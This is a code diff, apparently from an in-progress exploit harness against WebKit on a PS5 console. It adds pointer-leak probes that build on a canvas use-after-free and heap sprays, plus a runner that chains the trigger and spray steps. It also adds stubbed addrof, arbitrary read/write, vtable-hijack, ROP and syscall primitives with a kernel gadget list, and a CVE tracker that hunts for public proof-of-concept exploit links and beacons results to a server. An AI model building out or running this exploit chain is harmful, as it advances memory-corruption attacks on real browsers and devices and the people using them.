+          else if (item.obj && item.obj.buffer instanceof ArrayBuffer) out.push(item.obj.buffer);
+        }
+      }
+      return out;
+    },
+    strategy_markerPropagation: function () {
+      if (!window.alias) initVictimAlias();
+      window.alias.lineWidth = 44.44444;
+      var abs = this._collectABs(), hits = [], total = 0;
+      for (var i = 0; i < abs.length; i++) {
+        var f = new Float64Array(abs[i]); total += f.length;
+        for (var j = 0; j < f.length; j++) { if (Math.abs(f[j] - 44.44444) < 1e-6) { hits.push({ ab: i, index: j, hex: this._f2hex(f[j]) }); if (hits.length >= 8) break; } }
+        if (hits.length >= 8) break;
+      }
+      return { ok: hits.length > 0, strategy: "marker_propagation", hits: hits, total: total };
+    },
+    strategy_typedArrayLength: function () {
+      for (var i = 0; i < 20; i++) new Float64Array(96);
+      return { ok: false, strategy: "typed_array_length", reason: "TypedArray data in gigacage; wrapper ~48B; keine 768B bmalloc Klasse", allocated: 20 };
+    },
+    strategy_reentrancyLeak: function () {
+      if (!window.victim) initVictimAlias();
+      var fired = 0, arr = [], self = window.victim;
+      Object.defineProperty(arr, "0", { configurable: true, get: function () { fired++; try { self.setLineDash(new Array(50).fill(7.7)); } catch (e) {} return 1.5; } });
+      arr.length = 1; try { window.victim.setLineDash(arr); } catch (e2) {}
+      var dash = window.victim.getLineDash();
+      var transformA = null; try { transformA = window.victim.getTransform().a; } catch (e3) { transformA = null; }
+      return { ok: false, strategy: "reentrancy_leak", fired: fired, dashLen: dash.length, dash0: dash[0], transform_a: transformA };
+    },
+    strategy_abPointerScan: function () {
+      var abs = this._collectABs(), hits = [], total = 0;
+      for (var i = 0; i < abs.length; i++) {
+        var f = new Float64Array(abs[i]); total += f.length;
+        for (var j = 0; j < f.length; j++) { if (this._isPointerLike(f[j])) hits.push({ ab: i, index: j, value: f[j], hex: this._f2hex(f[j]) }); if (hits.length >= 8) break; }
+        if (hits.length >= 8) break;
+      }
+      return { ok: hits.length > 0, strategy: "ab_pointer_scan", scanned: abs.length, hits: hits, total: total };
+    },
+    strategy_stateStackLeak: function () {
+      if (!window.alias) initVictimAlias();
+      var saves = 100; for (var i = 0; i < saves; i++) window.alias.save();
+      var abs = [];
+      for (var sz = 1024; sz <= 8192; sz += 1024) {
+        for (var k = 0; k < 10; k++) { var ab = new ArrayBuffer(sz); abs.push(ab); window._addrof_pool.push({ ab: ab }); }
+      }
+      var hits = [], total = 0;
+      for (var a = 0; a < abs.length; a++) {
+        var f = new Float64Array(abs[a]); total += f.length;
+        for (var j = 0; j < f.length; j++) { if (this._isPointerLike(f[j])) hits.push({ index: j, hex: this._f2hex(f[j]) }); if (hits.length >= 8) break; }
+        if (hits.length >= 8) break;
+      }
+      for (var r = 0; r < saves; r++) { try { window.alias.restore(); } catch (e) { break; } }
+      return { ok: hits.length > 0, strategy: "state_stack_leak", saves: 100, abs_allocated: abs.length, hits: hits, total: total };
+    },
+    runOne: function (name) {
+      var map = { marker_propagation: this.strategy_markerPropagation, typed_array_length: this.strategy_typedArrayLength, reentrancy_leak: this.strategy_reentrancyLeak, ab_pointer_scan: this.strategy_abPointerScan, state_stack_leak: this.strategy_stateStackLeak };
+      var fn = map[name]; if (!fn) { this.log("[AR-ERR] unknown " + name); return; }
+      var res; try { res = fn.call(this); } catch (e) { res = { ok: false, strategy: name, error: e.message }; }
+      this.results.push({ name: name, ok: !!res.ok, at: Date.now() });
+      this.log(JSON.stringify(res));
+      sendBeaconResult("[AR]", res, null, false);
+      var st = $("ar-status"); if (st) { st.textContent = res.ok ? "HIT" : "NO HIT"; st.className = res.ok ? "pill proven" : "pill risk"; }
+      return res;
+    },
+    runAndLog: function () {
+      this.log("=== RUN ALL PROBES ===");
+      var names = ["marker_propagation", "typed_array_length", "reentrancy_leak", "ab_pointer_scan", "state_stack_leak"];
+      var success = 0;
+      for (var i = 0; i < names.length; i++) { var res = this.runOne(names[i]); if (res && res.ok) success++; }
+      this.log("=== DONE: success=" + success + "/5 ===");
+      if (success === 0) this.log("CONCLUSION: Kein Addrof. Braucht: Längen-Korruption, Fake-Object, oder anderen Bug.");
+      var st = $("ar-status"); if (st) { st.textContent = success + "/5"; st.className = success ? "pill proven" : "pill neg"; }
+    },
+    diagnostics: function () {
+      return {
+        current_primitive: "shared_canvas_state_via_uaf",
+        what_we_have: ["two canvas 2d contexts (victim, alias)", "reentrancy during getContext attribute getters", "marker doubles such as lineWidth"],
+        what_we_do_not_have: ["length corruption", "OOB read/write", "fake object", "cross-type reclaim"],
+        path_to_real_addrof: ["corrupt a JS object length or butterfly", "or obtain a type-confused view", "or receive a real tagged pointer from a DOM/JSC bug"],
+        why_canvas_alone_does_not_work: ["double-typed fields", "no length/pointer field", "m_buffer in C++ header"]
+      };
+    },
+    logDiagnostics: function () {
+      var d = this.diagnostics();
+      this.log(JSON.stringify(d, null, 2));
+      var st = $("ar-status"); if (st) { st.textContent = "DIAG"; st.className = "pill info"; }
+      return d;
+    }
+  };
+
+  var ExploitPrimitives = {
+    _lines: [],
+    _log: function (msg) {
+      this._lines.push(msg);
+      var el = $("prim-term"); if (el) { el.textContent = this._lines.join("\n"); el.scrollTop = el.scrollHeight; }
+      var pill = $("prim-status"); if (pill) { pill.textContent = "BLOCKED"; pill.className = "pill neg"; }
+    },
+    addrofPrecheck: function () {
+      var checks = { has_corrupted_view: false, has_butterfly_corruption: false, has_type_confusion: false, current_primitive: "shared_canvas_state_via_uaf", state_does_not_contain: ["length field", "pointer field", "backing store pointer"] };
+      var ready = checks.has_corrupted_view || checks.has_butterfly_corruption || checks.has_type_confusion;
+      return { ready: ready, reason: ready ? "preconditions met" : "no length corruption, no butterfly corruption, no type confusion", unblock_requires: ["corrupt a JS object length field", "corrupt a butterfly / indexing type", "build a type-confused view", "or leak a real tagged pointer from a DOM API"], checks: checks };
+    },
+    addrof: function (obj) {
+      var pre = this.addrofPrecheck();
+      if (!pre.ready) return { status: "BLOCKED", reason: pre.reason, preconditions: pre };
+      return { status: "NOT_IMPLEMENTED" };
+    },
+    showAddrofPatterns: function () {
+      var patterns = [
+        { name: "length_corruption", desc: "Corrupt JSArray length, read past it.", requires: "write on length field", status: "NOT_AVAILABLE" },
+        { name: "butterfly_corruption", desc: "Corrupt indexing type / butterfly.", requires: "controlled write of butterfly pointer", status: "NOT_AVAILABLE" },
+        { name: "type_confusion", desc: "Confuse two cell types that share a size class.", requires: "cross-type reclaim of freed cell", status: "NOT_AVAILABLE" },
+        { name: "dom_api_leak", desc: "DOM getter returns an untagged address.", requires: "an API bug that leaks a pointer", status: "NOT_AVAILABLE" }
+      ];
+      this._log(JSON.stringify(patterns, null, 2));
+      return patterns;
+    },
+    arbRWPrecheck: function () { var addrof = this.addrofPrecheck(); return { ready: false, addrof_ready: addrof.ready, reason: "arbitrary read/write needs a working addrof plus a corrupted backing store" }; },
+    arbRead64: function (addr) { var pre = this.arbRWPrecheck(); var hex = typeof addr === "number" ? "0x" + addr.toString(16) : String(addr); return { status: "BLOCKED", op: "arbRead64", addr: hex, reason: pre.reason, preconditions: pre }; },
+    arbWrite64: function (addr, val) { var pre = this.arbRWPrecheck(); var hex = typeof addr === "number" ? "0x" + addr.toString(16) : String(addr); return { status: "BLOCKED", op: "arbWrite64", addr: hex, value: String(val), reason: pre.reason, preconditions: pre }; },
+    vtablePrecheck: function () { return { ready: false, arbRead_ready: false, arbWrite_ready: false, reason: "vtable hijack needs verified arbRead and arbWrite", unblock_requires: ["addrof", "arbRead64", "arbWrite64"] }; },
+    vtableHijack: function (victimObj, fakeVtableAddr) { var pre = this.vtablePrecheck(); return { status: "BLOCKED", op: "vtableHijack", reason: pre.reason, preconditions: pre }; },
+    validateGadgets: function () {
+      var rows = [
+        { name: "base_claim", verified: false, detail: "no kernel text base resolved" },
+        { name: "sysent_claim", verified: false, detail: "0xffffffff81093780 reference only" },
+        { name: "swapgs_sysretq", verified: false, detail: "gadget bytes not scanned" },
+        { name: "pop_rax", verified: false, detail: "gadget bytes not scanned" },
+        { name: "pop_rbx", verified: false, detail: "gadget bytes not scanned" },
+        { name: "mov_rbx_rax", verified: false, detail: "gadget bytes not scanned" },
+        { name: "pop_rcx", verified: false, detail: "gadget bytes not scanned" },
+        { name: "pop_r11", verified: false, detail: "gadget bytes not scanned" },
+        { name: "pop_rsp", verified: false, detail: "gadget bytes not scanned" }
+      ];
+      this._log("=== KERNEL ARSENAL VALIDATE ===");
+      for (var i = 0; i < rows.length; i++) this._log(rows[i].name + ": verified=false — " + rows[i].detail);
+      this._log("CONCLUSION: no gadget verified. ROP and syscall stay BLOCKED.");
+      return { status: "BLOCKED", gadgets: rows };
+    },
+    ropPrecheck: function () { return { ready: false, arbWrite_ready: false, text_base_known: false, gadget_offsets_verified: false, reason: "ROP needs arbWrite, known text base, and verified gadget offsets" }; },
+    ropChain: function (gadgets, target) { var pre = this.ropPrecheck(); return { status: "BLOCKED", op: "ropChain", reason: pre.reason, preconditions: pre }; },
+    syscallPrecheck: function () { return { ready: false, rop_ready: false, kernel_text_base_known: false, reason: "syscall needs verified ROP chain and known kernel text base" }; },
+    syscall: function (number, a1, a2, a3) { var pre = this.syscallPrecheck(); return { status: "BLOCKED", op: "syscall", number: number, reason: pre.reason, preconditions: pre }; },
+    dependencyChain: function () {
+      return {
+        addrof: { status: "BLOCKED", needs: "length corruption | butterfly corruption | type confusion | DOM pointer leak" },
+        arbRead: { status: "BLOCKED", needs: "addrof" },
+        arbWrite: { status: "BLOCKED", needs: "addrof" },
+        vtableHijack: { status: "BLOCKED", needs: "arbRead + arbWrite" },
+        ropChain: { status: "BLOCKED", needs: "arbWrite + verified text base + verified gadgets" },
+        syscall: { status: "BLOCKED", needs: "ROP chain" }
+      };
+    },
+    showDependencyChain: function () {
+      var dep = this.dependencyChain(); var keys = Object.keys(dep);
+      for (var i = 0; i < keys.length; i++) this._log(keys[i] + ": status=" + dep[keys[i]].status + " needs=" + dep[keys[i]].needs);
+      this._log("ROOT BLOCKER: addrof");
+      return dep;
+    },
+    checkAll: function () {
+      var rows = [["addrofPrecheck", this.addrofPrecheck()], ["arbRWPrecheck", this.arbRWPrecheck()], ["vtablePrecheck", this.vtablePrecheck()], ["ropPrecheck", this.ropPrecheck()], ["syscallPrecheck", this.syscallPrecheck()]];
+      for (var i = 0; i < rows.length; i++) this._log(rows[i][0] + ": ready=" + rows[i][1].ready + " reason=" + rows[i][1].reason);
+      this._log("RESULT: 0/" + rows.length + " ready. ROOT BLOCKER: addrof");
+      return rows.map(function (r) { return { name: r[0], ready: r[1].ready }; });
+    },
+    runAndLog: function (fnName, args) {
+      var fn = this[fnName]; if (typeof fn !== "function") { this._log("[PRIM-ERR] unknown " + fnName); return; }
+      var res = fn.apply(this, args || []);
+      if (["checkAll", "showDependencyChain", "showAddrofPatterns", "validateGadgets"].indexOf(fnName) === -1) this._log("[" + fnName + "] " + JSON.stringify(res));
+      return res;
+    }
+  };
+
+  function verifyPreRead() {
+    if (!window.victim || !window.alias) initVictimAlias();
+    var v = Array.from(window.victim.getImageData(0, 0, 2, 2).data);
+    var a = Array.from(window.alias.getImageData(0, 0, 2, 2).data);
+    return { op: "verify_pre_read", victim8: v.slice(0, 8), alias8: a.slice(0, 8) };
+  }
+
+  window.Registry = {
+    trigger_uaf_real: function () { return triggerBitmapUaf("A"); },
+    verify_spray_50: function () { var n = doSpray(50, "768B_1x1_same", false); return { sprayed: n, len: window._verify_spray.length }; },
+    verify_post_read: function () { return runM5Fixed(false, false); },
+    verify_pre_read: verifyPreRead,
+    stateStackLeak: stateStackLeak,
+    classes: function () { return window.eval(DBG_JS.CLASSES); },
+    victimIdx: function () { return { victimIdx: state.victimIdx, input: $("s4-victim-idx") ? $("s4-victim-idx").value : null }; },
+    state: readCtx,
+    log_tail: function (n) { var count = Number(n) || 20; return state.lines.slice(-count); },
+    log_clear: function () { KerlapseDebug.lines = []; var el = $("dbg-term"); if (el) el.textContent = ""; var c = $("dbg-count"); if (c) c.textContent = "0 LINES"; return { cleared: true }; },
+    alias_exists: function () { return { victim: !!window.victim, alias: !!window.alias }; },
+    spray_len: function () { return { sprayLen: (window._verify_spray || []).length }; },
+    p2i: function (v) { return { op: "p2i", input: Number(v), hex: f2hex(Number(v)) }; },
+    i2p: function (v) { var buf = new ArrayBuffer(8); var u = new Uint32Array(buf); var f = new Float64Array(buf); u[0] = Number(v) >>> 0; u[1] = 0; return { op: "i2p", input: u[0], float: f[0] }; },
+    isPointerLike: function (v) { return { op: "isPointerLike", input: Number(v), result: isPointerLike(Number(v)) }; },
+    webgl_probe: function () {
+      var c = document.createElement("canvas"); var gl = null;
+      try { gl = c.getContext("webgl") || c.getContext("experimental-webgl"); } catch (e) { gl = null; }
+      if (!gl) return { ok: false, reason: "no webgl" };
+      return { ok: true, vendor: gl.getParameter(gl.VENDOR), renderer: gl.getParameter(gl.RENDERER), version: gl.getParameter(gl.VERSION) };
+    },
+    webgl_diag: function () { var base = this.webgl_probe(); base.note = "WebGL context is a separate backing store."; return base; },
+    Addrof: {
+      marker_propagation: function () { return AddrofProbe.strategy_markerPropagation(); },
+      typed_array_length: function () { return AddrofProbe.strategy_typedArrayLength(); },
+      reentrancy_leak: function () { return AddrofProbe.strategy_reentrancyLeak(); },
+      ab_pointer_scan: function () { return AddrofProbe.strategy_abPointerScan(); },
+      state_stack_leak: function () { return AddrofProbe.strategy_stateStackLeak(); }
+    }
+  };
+
+  var KerlapseDebug = {
+    lines: [], _busy: false,
+    log: function (msg) {
+      this.lines.push(msg);
+      var el = $("dbg-term"); if (el) { el.textContent = this.lines.join("\n"); el.scrollTop = el.scrollHeight; }
+      var c = $("dbg-count"); if (c) c.textContent = this.lines.length + " LINES";
+      var st = $("dbg-status"); if (st) { st.textContent = "LOG"; st.className = "pill info"; }
+    },
+    run: function (fnName, args) {
+      var self = this; args = args || [];
+      this.log("[DBG-FN] " + fnName + " args=" + JSON.stringify(args));
+      var reg = window.Registry || {};
+      var fn = reg[fnName] || (reg.Addrof && reg.Addrof[fnName]) || window[fnName];
+      if (typeof fn !== "function") { this.log("[DBG-ERR] UNKNOWN_FN: " + fnName); return; }
+      try {
+        var res = fn.apply(null, args);
+        if (res && typeof res.then === "function") {
+          return res.then(function (v) { self.log("[DBG-OUT] " + JSON.stringify(v)); sendBeaconResult("[DBG]", { fn: fnName, out: v }, null, false); return v; });
+        }
+        this.log("[DBG-OUT] " + JSON.stringify(res));
+        sendBeaconResult("[DBG]", { fn: fnName, out: res }, null, false);
+        return res;
+      } catch (e) { this.log("[DBG-ERR] " + (e && e.message ? e.message : String(e))); }
+    },
+    runJS: function (key) {
+      var code = DBG_JS[key];
+      if (!code) { this.log("[DBG-ERR] UNKNOWN_JS: " + key); return; }
+      try {
+        var res = window.eval(code);
+        this.log("[DBG-OUT] " + JSON.stringify(res));
+        sendBeaconResult("[DBG]", { key: key, out: res }, null, false);
+        var st = $("dbg-status"); if (st) { st.textContent = key; st.className = "pill info"; }
+        return res;
+      } catch (e) { this.log("[DBG-ERR] " + (e && e.message ? e.message : String(e))); }
+    },
+    runAll: async function () {
+      if (this._busy) { this.log("[DBG] sequence running"); return; }
+      this._busy = true;
+      try {
+        await Promise.resolve(this.run("trigger_uaf_real")); await sleep(800);
+        await Promise.resolve(this.run("verify_spray_50")); await sleep(1200);
+        await Promise.resolve(this.run("verify_post_read")); await sleep(400);
+        this.runJS("VICTIM_SET"); await sleep(200);
+        this.runJS("SH"); await sleep(400);
+        this.runJS("RE"); await sleep(400);
+        this.runJS("RE2");
+        this.log("[DBG] FULL SEQUENCE DONE");
+      } finally { this._busy = false; }
+    }
+  };
+  window.KerlapseDebug = KerlapseDebug;
+  window.AddrofProbe = AddrofProbe;
+  window.ExploitPrimitives = ExploitPrimitives;
+  window.DBG_JS = DBG_JS;
+
+  var BUG_KEY = "kerlapse_v8_bugs";
+  var PS5_SAFARI = [17, 0, 0];
+  var BUG_SEED = [
+    { id: "CVE-2023-42916", comp: "WebKit", desc: "Out-of-bounds read. Bösartiger Web-Content kann Speicher preisgeben.", fix: "Safari 17.1.2", poc: "", status: "unknown" },
+    { id: "CVE-2023-42917", comp: "WebKit", desc: "Memory Corruption. Bösartiger Web-Content kann Code ausführen.", fix: "Safari 17.1.2", poc: "", status: "unknown" },
+    { id: "CVE-2024-23222", comp: "WebKit", desc: "Type Confusion. Bösartiger Web-Content kann Code ausführen.", fix: "Safari 17.3", poc: "", status: "unknown" },
+    { id: "CVE-2024-44308", comp: "JavaScriptCore", desc: "Bösartiger Web-Content kann Code ausführen. Notfall-Update Nov 2024.", fix: "Safari 18.1.1", poc: "", status: "unknown" },
+    { id: "CVE-2024-44309", comp: "WebKit", desc: "Cookie-Verarbeitung. Cross-Site-Scripting.", fix: "Safari 18.1.1", poc: "", status: "unknown" },
+    { id: "CVE-2024-54505", comp: "WebKit", desc: "Use-after-free. Speicher-Korruption.", fix: "Safari 18.2", poc: "", status: "unknown" },
+    { id: "CVE-2025-43529", comp: "WebKit", desc: "Use-after-free. Codeausführung. Ausgenutzt gemeldet.", fix: "Safari 26.2", poc: "", status: "unknown" }
+  ];
+
+  function escHtml(s) { return String(s == null ? "" : s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;"); }
+
+  function normalizeBug(b) {
+    var st = String(b && b.status || "unknown");
+    if (st !== "OPEN" && st !== "PATCHED") st = "unknown";
+    return { id: String(b && b.id || "").trim(), comp: String(b && b.comp || "").trim(), desc: String(b && b.desc || "").trim(), fix: String(b && b.fix || "").trim(), poc: String(b && b.poc || "").trim(), status: st };
+  }
+
+  function cmpVer(a, b) { for (var i = 0; i < 3; i++) { if ((a[i] || 0) !== (b[i] || 0)) return (a[i] || 0) - (b[i] || 0); } return 0; }
+
+  function classifyFix(fix) {
+    var s = String(fix || "").trim();
+    var m = s.match(/(\d+)\.(\d+)(?:\.(\d+))?/);
+    if (!m) return { kind: "UNKLAR", label: "UNKLAR", pill: "", text: "Fix-Version nicht parsebar — manuell gegen Advisories prüfen" };
+    var v = [Number(m[1] || 0), Number(m[2] || 0), Number(m[3] || 0)];
+    if (cmpVer(v, PS5_SAFARI) <= 0) return { kind: "VORHER", label: "VOR 17.0", pill: "proven", text: "Fix vor PS5-Baseline (Safari 17.0)" };
+    return { kind: "NACHHER", label: "NACH 17.0", pill: "risk", text: "Fix nach PS5-Baseline — auf 14.22 möglicherweise offen" };
+  }
+
+  function loadBugs() {
+    try {
+      var raw = localStorage.getItem(BUG_KEY);
+      if (raw) {
+        var parsed = JSON.parse(raw);
+        if (parsed && Array.isArray(parsed.bugs)) { bugs = parsed.bugs.map(normalizeBug); return; }
+      }
+    } catch (e) {}
+    bugs = BUG_SEED.slice();
+    saveBugs();
+  }
+
+  function saveBugs() { try { localStorage.setItem(BUG_KEY, JSON.stringify({ bugs: bugs })); } catch (e) {} }
+
+  function renderBugs() {
+    var tbody = $("bug-tbody"); if (!tbody) return;
+    tbody.innerHTML = "";
+    for (var i = 0; i < bugs.length; i++) {
+      var b = bugs[i]; var cls = classifyFix(b.fix);
+      var tr = document.createElement("tr");
+      tr.innerHTML = "<td><code>" + escHtml(b.id) + "</code></td>" +
+        "<td>" + escHtml(b.comp) + "</td>" +
+        "<td>" + escHtml(b.desc) + "</td>" +
+        "<td><code>" + escHtml(b.fix) + "</code></td>" +
+        "<td><span class='pill " + cls.pill + "'>" + escHtml(cls.label) + "</span></td>" +
+        "<td><select data-bug-status='" + escHtml(b.id) + "'>" +
+          "<option value='unknown'" + (b.status === "unknown" ? " selected" : "") + ">unknown</option>" +
+          "<option value='OPEN'" + (b.status === "OPEN" ? " selected" : "") + ">OPEN</option>" +
+          "<option value='PATCHED'" + (b.status === "PATCHED" ? " selected" : "") + ">PATCHED</option>" +
+        "</select></td>" +
+        "<td><button type='button' data-bug-test='" + escHtml(b.id) + "'>TEST</button> <button type='button' data-bug-del='" + escHtml(b.id) + "'>DEL</button></td>";
+      tbody.appendChild(tr);
+    }
+    var cnt = $("bug-count"); if (cnt) cnt.textContent = bugs.length + " CVEs";
+    refreshBugTest();
+  }
+
+  function refreshBugTest() {
+    document.querySelectorAll("[data-bug-test]").forEach(function (btn) {
+      btn.addEventListener("click", function () {
+        var cve = btn.getAttribute("data-bug-test");
+        var r = window.Registry.bug_test(cve);
+        appendTerm("[BUGTEST] " + JSON.stringify(r), true);
+      });
+    });
+    document.querySelectorAll("[data-bug-status]").forEach(function (sel) {
+      sel.addEventListener("change", function () {
+        var cve = sel.getAttribute("data-bug-status");
+        var r = window.Registry.bug_set(cve, sel.value);
+        appendTerm("[BUGSTATUS] " + JSON.stringify(r), true);
+        renderBugs();
+      });
+    });
+    document.querySelectorAll("[data-bug-del]").forEach(function (btn) {
+      btn.addEventListener("click", function () {
+        var cve = btn.getAttribute("data-bug-del");
+        window.Registry.bug_del(cve);
+        renderBugs();
+      });
+    });
+  }
+
+  window.Registry.bug_list = function () { return bugs.slice(); };
+  window.Registry._saveBugList = function (list) { bugs = list.map(normalizeBug); saveBugs(); renderBugs(); };
+  window.Registry.bug_test = function (cve) {
+    var e = bugs.find(function (x) { return x.id === cve; });
+    if (!e) return { error: "not_found", cve: cve };
+    try { navigator.sendBeacon("/send_result", JSON.stringify({ tag: "[BUGTEST]", cve: cve, comp: e.comp, fix: e.fix, status: e.status, session: state.sessionId, t: Date.now() })); } catch (err) {}
+    return { ok: true, cve: cve };
+  };
+  window.Registry.bug_set = function (cve, status) {
+    var e = bugs.find(function (x) { return x.id === cve; });
+    if (!e) return { error: "not_found", cve: cve };
+    e.status = status; saveBugs();
+    return { ok: true, cve: cve, status: status };
+  };
+  window.Registry.bug_add = function (cve, comp, desc, fix, poc) {
+    bugs.push(normalizeBug({ id: cve, comp: comp || "WebKit", desc: desc || "", fix: fix || "", poc: poc || "", status: "unknown" }));
+    saveBugs(); renderBugs();
+    return { ok: true, added: cve, total: bugs.length };
+  };
+  window.Registry.bug_del = function (cve) {
+    bugs = bugs.filter(function (x) { return x.id !== cve; });
+    saveBugs();
+    return { ok: true, deleted: cve, remaining: bugs.length };
+  };
+  window.Registry.bug_clear = function () { bugs = []; saveBugs(); renderBugs(); return { ok: true }; };
+
+  window.Registry.scan_list_cves = function () {
+    return bugs.map(function (e) { return { id: e.id, fix: e.fix, status: e.status, poc: e.poc }; });
+  };
+  window.Registry.scan_find_poc_url = async function (cve) {
+    var e = bugs.find(function (x) { return x.id === cve; });
+    if (e && e.poc && e.poc.length > 0) return { url: e.poc, source: "bug_list" };
+    var af = document.getElementById("scan-autofetch");
+    if (!af || af.value !== "ON") return { url: null, source: "disabled" };
+    try {
+      var r = await fetch("https://services.nvd.nist.gov/rest/json/cves/2.0?cveId=" + encodeURIComponent(cve));
+      if (!r.ok) return { url: null, source: "nvd_" + r.status };
+      var j = await r.json();
+      var v = j.vulnerabilities && j.vulnerabilities[0];
+      var refs = (v && v.cve && v.cve.references) || [];
+      var poc = refs.filter(function (x) { return /github\.com|exploit-db\.com|gist\.github/.test(x.url || ""); });
+      if (poc.length) return { url: poc[0].url, source: "nvd" };
+    } catch (err) { return { url: null, source: "nvd_err", detail: err.message }; }
+    return { url: null, source: "not_found" };
+  };
+
+  window.Registry.scan_one = async function (cve) {
+    var sEl = document.getElementById("scan-status");
+    var tEl = document.getElementById("scan-term");
+    var lg = function (m) { if (tEl) { tEl.textContent += "\n[" + new Date().toISOString().slice(11, 19) + "] " + m; tEl.scrollTop = tEl.scrollHeight; } };
+    if (sEl) { sEl.textContent = "SCAN " + cve; sEl.className = "pill risk"; }
+    lg("[SCAN] " + cve + " start");
+    try { navigator.sendBeacon("/send_result", JSON.stringify({ tag: "[POC-RUN-START]", cve: cve, session: state.sessionId, t: Date.now() })); } catch (e0) {}
+    var res = { cve: cve, status: "PENDING" };
+    try {
+      var pi = await this.scan_find_poc_url(cve);
+      res.source = pi.source; res.url = pi.url || null;
+      if (!pi.url) { res.status = "NO_POC_URL"; lg("[SCAN] " + cve + " → NO_POC_URL"); }
+      else { res.status = "NOT_EXECUTED"; res.error = "PoC-URL nur nachgeschlagen"; lg("[SCAN] " + cve + " URL gefunden, nicht ausgeführt"); }
+    } catch (e) { res.status = "ERROR"; res.error = e.message; }
+    try { navigator.sendBeacon("/send_result", JSON.stringify({ tag: "[POC-RUN-END]", cve: cve, status: res.status, source: res.source, url: res.url || null, session: state.sessionId, t: Date.now() })); } catch (e1) {}
+    try {
+      var all = JSON.parse(localStorage.getItem("kerlapse_scan_results") || "{}");
+      all[cve] = { status: res.status, source: res.source, ts: Date.now() };
+      localStorage.setItem("kerlapse_scan_results", JSON.stringify(all));
+    } catch (e2) {}
+    if (sEl) { sEl.textContent = res.status; sEl.className = "pill " + (res.status === "NO_POC_URL" ? "info" : "risk"); }
+    refreshScanResults();
+    return res;
+  };
+
+  window.Registry.scan_selected = async function () {
+    var s = document.getElementById("scan-cve-select");
+    if (!s || !s.value) return { error: "no_selection" };
+    return await this.scan_one(s.value);
+  };
+
+  window.Registry.scan_all = async function () {
+    var list = this.scan_list_cves();
+    var d = parseInt((document.getElementById("scan-delay") || {}).value || "2000", 10);
+    var sEl = document.getElementById("scan-status");
+    var pEl = document.getElementById("scan-progress");
+    var tEl = document.getElementById("scan-term");
+    var lg = function (m) { if (tEl) { tEl.textContent += "\n[" + new Date().toISOString().slice(11, 19) + "] " + m; tEl.scrollTop = tEl.scrollHeight; } };
+    if (sEl) { sEl.textContent = "SCAN ALL"; sEl.className = "pill risk"; }
+    lg("=== SCAN ALL: " + list.length + " CVEs ===");
+    window._scanStopFlag = false;
+    var results = [];
+    for (var i = 0; i < list.length; i++) {
+      if (window._scanStopFlag) { lg("=== STOP at " + i + "/" + list.length + " ==="); break; }
+      if (pEl) pEl.textContent = (i + 1) + "/" + list.length + " — " + list[i].id;
+      results.push(await this.scan_one(list[i].id));
+      await new Promise(function (r) { setTimeout(r, d); });
+    }
+    if (sEl) { sEl.textContent = "SCAN DONE"; sEl.className = "pill proven"; }
+    if (pEl) pEl.textContent = "Done: " + results.length;
+    lg("=== SCAN ALL DONE ===");
+    refreshScanResults();
+    return { total: results.length };
+  };
+
+  window.Registry.scan_stop = function () { window._scanStopFlag = true; return { ok: true }; };
+  window.Registry.scan_results = function () { return JSON.parse(localStorage.getItem("kerlapse_scan_results") || "{}"); };
+  window.Registry.scan_clear = function () { localStorage.removeItem("kerlapse_scan_results"); refreshScanResults(); return { ok: true }; };
+
+  function refreshScanSelect() {
+    var sel = document.getElementById("scan-cve-select");
+    if (!sel) return;
+    var prev = sel.value;
+    sel.innerHTML = "";
+    for (var i = 0; i < bugs.length; i++) {
+      var opt = document.createElement("option");
+      opt.value = bugs[i].id;
+      opt.textContent = bugs[i].id + " — " + (bugs[i].comp || "") + (bugs[i].poc ? " [PoC]" : "");
+      sel.appendChild(opt);
+    }
+    if (prev && Array.from(sel.options).some(function (o) { return o.value === prev; })) sel.value = prev;
+  }
+
+  function refreshScanResults() {
+    var container = document.getElementById("scan-results-table");
+    if (!container) return;
+    var results = JSON.parse(localStorage.getItem("kerlapse_scan_results") || "{}");
+    var keys = Object.keys(results);
+    var cnt = document.getElementById("scan-result-count");
+    if (cnt) cnt.textContent = String(keys.length);
+    container.innerHTML = "";
+    if (!keys.length) { container.innerHTML = "<p class='sub' style='padding:8px'>Keine Scan-Ergebnisse.</p>"; return; }
+    var table = document.createElement("table");
+    table.className = "ref-table";
+    table.innerHTML = "<thead><tr><th>CVE</th><th>Status</th><th>Source</th><th>Zeit</th></tr></thead>";
+    var tbody = document.createElement("tbody");
+    keys.sort();
+    for (var i = 0; i < keys.length; i++) {
+      var r = results[keys[i]];
+      var tr = document.createElement("tr");
+      tr.innerHTML = "<td><code>" + escHtml(keys[i]) + "</code></td>" +
+        "<td><span class='pill " + (r.status === "NO_POC_URL" ? "info" : "risk") + "'>" + escHtml(r.status) + "</span></td>" +
+        "<td>" + escHtml(r.source || "-") + "</td>" +
+        "<td>" + new Date(r.ts || 0).toLocaleTimeString() + "</td>";
+      tbody.appendChild(tr);
+    }
+    table.appendChild(tbody);
+    container.appendChild(table);
+  }
+
+  // ==== LAB Module ====
+  var LAB_KEY = "kerlapse_lab_history";
+  function labHistory() { try { var r = JSON.parse(localStorage.getItem(LAB_KEY) || "[]"); return Array.isArray(r) ? r : []; } catch (e) { return []; } }
+  function labSave(entry) {
+    try {
+      var h = labHistory();
+      h.push(entry);
+      if (h.length > 200) h = h.slice(-200);
+      localStorage.setItem(LAB_KEY, JSON.stringify(h));
+      renderLabHistory();
+    } catch (e) {}
+  }
+
+  function labLog(msg) { var el = $("lab-term"); if (el) { el.textContent += "\n" + msg; el.scrollTop = el.scrollHeight; } }
+
+  function renderLabHistory() {
+    var el = $("lab-history"); if (!el) return;
+    var h = labHistory();
+    var cnt = $("lab-count"); if (cnt) cnt.textContent = String(h.length);
+    el.innerHTML = "";
+    if (!h.length) { el.innerHTML = "<p class='sub' style='padding:8px'>Leer.</p>"; return; }
+    for (var i = h.length - 1; i >= 0; i--) {
+      var e = h[i];
+      var div = document.createElement("div");
+      div.style.cssText = "padding:6px 8px;border-bottom:1px solid rgba(88,174,255,.15);font-size:11px;font-family:monospace";
+      div.textContent = "[" + new Date(e.ts).toLocaleString() + "] " + e.test + " " + JSON.stringify(e.data);
+      el.appendChild(div);
+    }
+  }
+
+  function renderLabFeatures(data) {
+    var tbody = $("lab-feature-body"); if (!tbody) return;
+    tbody.innerHTML = "";
+    var keys = Object.keys(data);
+    for (var i = 0; i < keys.length; i++) {
+      var k = keys[i]; var v = data[k];
+      var tr = document.createElement("tr");
